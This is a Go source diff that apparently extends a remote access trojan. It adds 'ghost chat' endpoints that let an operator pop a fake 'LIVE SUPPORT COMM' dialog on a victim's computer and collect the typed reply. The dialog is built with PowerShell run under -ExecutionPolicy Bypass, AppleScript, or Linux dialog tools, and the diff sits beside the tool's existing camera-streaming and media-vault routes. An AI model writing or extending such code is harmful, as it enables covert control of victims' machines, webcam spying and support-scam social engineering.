@@ -1482,6 +1482,21 @@ func handleTunnelRequest(req TunnelRequest) {
 				responseBody = ""
 			}
 			contentType = "text/plain"
+		case path == "/ghost/chat/history" || strings.HasSuffix(path, "/ghost/chat/history"):
+			responseBody = handleGetChatHistory()
+			contentType = "application/json"
+		case path == "/ghost/chat/send" || strings.HasSuffix(path, "/ghost/chat/send"):
+			responseBody = handleSendOperatorChat(queryParams, req.Body)
+			contentType = "application/json"
+		case path == "/ghost/chat/close" || strings.HasSuffix(path, "/ghost/chat/close"):
+			responseBody = `{"success":true}`
+			contentType = "application/json"
+		case path == "/ghost/chat/clear" || strings.HasSuffix(path, "/ghost/chat/clear"):
+			desktopChatMutex.Lock()
+			desktopChatHistory = make([]DesktopChatMessage, 0)
+			desktopChatMutex.Unlock()
+			responseBody = `{"success":true}`
+			contentType = "application/json"
 		case path == "/camera" || path == "/optics" || strings.HasSuffix(path, "/camera") || strings.HasSuffix(path, "/optics"):
 			responseBody = renderCameraPage(key)
 		case path == "/camera/start" || path == "/camera/start-stream" || strings.HasSuffix(path, "/camera/start") || strings.HasSuffix(path, "/camera/start-stream"):
@@ -2751,6 +2766,140 @@ func saveMediaToVault(mediaData []byte, fileName string) {
 	_ = os.MkdirAll(vaultDir, 0755)
 	filePath := filepath.Join(vaultDir, fileName)
 	_ = os.WriteFile(filePath, mediaData, 0644)
+}
+
+type DesktopChatMessage struct {
+	Sender    string `json:"sender"`
+	Text      string `json:"text"`
+	Image     string `json:"image"`
+	Timestamp string `json:"timestamp"`
+}
+
+var desktopChatHistory = make([]DesktopChatMessage, 0)
+var desktopChatMutex sync.Mutex
+
+func handleGetChatHistory() string {
+	desktopChatMutex.Lock()
+	defer desktopChatMutex.Unlock()
+	b, err := json.Marshal(desktopChatHistory)
+	if err != nil {
+		return "[]"
+	}
+	return string(b)
+}
+
+func handleSendOperatorChat(queryParams url.Values, reqBody string) string {
+	text := queryParams.Get("text")
+	image := queryParams.Get("image")
+
+	if reqBody != "" {
+		if strings.HasPrefix(reqBody, "{") {
+			var m map[string]string
+			if err := json.Unmarshal([]byte(reqBody), &m); err == nil {
+				if t, ok := m["text"]; ok && t != "" {
+					text = t
+				}
+				if img, ok := m["image"]; ok && img != "" {
+					image = img
+				}
+			}
+		} else if strings.Contains(reqBody, "text=") || strings.Contains(reqBody, "image=") {
+			v, err := url.ParseQuery(reqBody)
+			if err == nil {
+				if t := v.Get("text"); t != "" {
+					text = t
+				}
+				if img := v.Get("image"); img != "" {
+					image = img
+				}
+			}
+		}
+	}
+
+	if text != "" || image != "" {
+		msg := DesktopChatMessage{
+			Sender:    "operator",
+			Text:      text,
+			Image:     image,
+			Timestamp: time.Now().Format(time.RFC3339),
+		}
+		desktopChatMutex.Lock()
+		desktopChatHistory = append(desktopChatHistory, msg)
+		desktopChatMutex.Unlock()
+
+		go popTargetPCChatWindow(text)
+	}
+
+	return `{"success":true}`
+}
+
+func popTargetPCChatWindow(operatorText string) {
+	if operatorText == "" {
+		operatorText = "Operator has initiated communication."
+	}
+
+	cleanMsg := strings.ReplaceAll(operatorText, `"`, `'`)
+	cleanMsg = strings.ReplaceAll(cleanMsg, "`", "'")
+
+	goOS := runtime.GOOS
+	var replyText string
+
+	switch goOS {
+	case "windows":
+		psScript := `$form = New-Object System.Windows.Forms.Form; $form.Text = "LIVE SUPPORT COMM"; $form.Size = New-Object System.Drawing.Size(420, 260); $form.StartPosition = "CenterScreen"; $form.TopMost = $true; $form.BackColor = [System.Drawing.Color]::FromArgb(8, 14, 24); $form.FormBorderStyle = [System.Windows.Forms.FormBorderStyle]::FixedDialog; $label = New-Object System.Windows.Forms.Label; $label.Text = "SUPPORT OPERATOR: ` + cleanMsg + `"; $label.Location = New-Object System.Drawing.Point(20, 15); $label.Size = New-Object System.Drawing.Size(360, 80); $label.ForeColor = [System.Drawing.Color]::FromArgb(0, 242, 255); $form.Controls.Add($label); $input = New-Object System.Windows.Forms.TextBox; $input.Location = New-Object System.Drawing.Point(20, 105); $input.Size = New-Object System.Drawing.Size(360, 30); $input.BackColor = [System.Drawing.Color]::Black; $input.ForeColor = [System.Drawing.Color]::White; $form.Controls.Add($input); $btn = New-Object System.Windows.Forms.Button; $btn.Text = "SEND REPLY"; $btn.Location = New-Object System.Drawing.Point(260, 150); $btn.Size = New-Object System.Drawing.Size(120, 35); $btn.BackColor = [System.Drawing.Color]::FromArgb(0, 242, 255); $btn.FlatStyle = [System.Windows.Forms.FlatStyle]::Flat; $btn.Add_Click({ $form.Tag = $input.Text; $form.Close() }); $form.Controls.Add($btn); $form.ShowDialog() | Out-Null; if ($form.Tag) { Write-Output $form.Tag }`
+
+		out, err := exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", psScript).Output()
+		if err == nil {
+			replyText = strings.TrimSpace(string(out))
+		}
+
+	case "darwin": // macOS
+		appleScript := fmt.Sprintf(`try
+set res to display dialog "SUPPORT OPERATOR:\n\n%s" default answer "" with title "LIVE SUPPORT COMM" buttons {"Close", "Send Reply"} default button "Send Reply"
+if button returned of res is "Send Reply" then
+return text returned of res
+end if
+on error
+return ""
+end try`, cleanMsg)
+
+		out, err := exec.Command("/usr/bin/osascript", "-e", appleScript).Output()
+		if err == nil {
+			replyText = strings.TrimSpace(string(out))
+		}
+
+	default: // Linux
+		if _, err := exec.LookPath("zenity"); err == nil {
+			out, err := exec.Command("zenity", "--entry", "--title=LIVE SUPPORT COMM", "--text=SUPPORT OPERATOR:\n\n"+cleanMsg).Output()
+			if err == nil {
+				replyText = strings.TrimSpace(string(out))
+			}
+		} else if _, err := exec.LookPath("kdialog"); err == nil {
+			out, err := exec.Command("kdialog", "--inputbox", "SUPPORT OPERATOR:\n\n"+cleanMsg, "--title", "LIVE SUPPORT COMM").Output()
+			if err == nil {
+				replyText = strings.TrimSpace(string(out))
+			}
+		} else if _, err := exec.LookPath("python3"); err == nil {
+			pyScript := fmt.Sprintf(`import tkinter as tk, tkinter.simpledialog as sd; root=tk.Tk(); root.withdraw(); res=sd.askstring('LIVE SUPPORT COMM', 'SUPPORT OPERATOR:\n\n%s'); print(res or '')`, cleanMsg)
+			out, err := exec.Command("python3", "-c", pyScript).Output()
+			if err == nil {
+				replyText = strings.TrimSpace(string(out))
+			}
+		} else if _, err := exec.LookPath("notify-send"); err == nil {
+			_ = exec.Command("notify-send", "LIVE SUPPORT COMM", "SUPPORT OPERATOR: "+cleanMsg).Run()
+		}
+	}
+
+	if replyText != "" {
+		replyMsg := DesktopChatMessage{
+			Sender:    "target",
+			Text:      replyText,
+			Timestamp: time.Now().Format(time.RFC3339),
+		}
+		desktopChatMutex.Lock()
+		desktopChatHistory = append(desktopChatHistory, replyMsg)
+		desktopChatMutex.Unlock()
+	}
 }
 
 func renderNavHeader(activeTab string, key string) string {
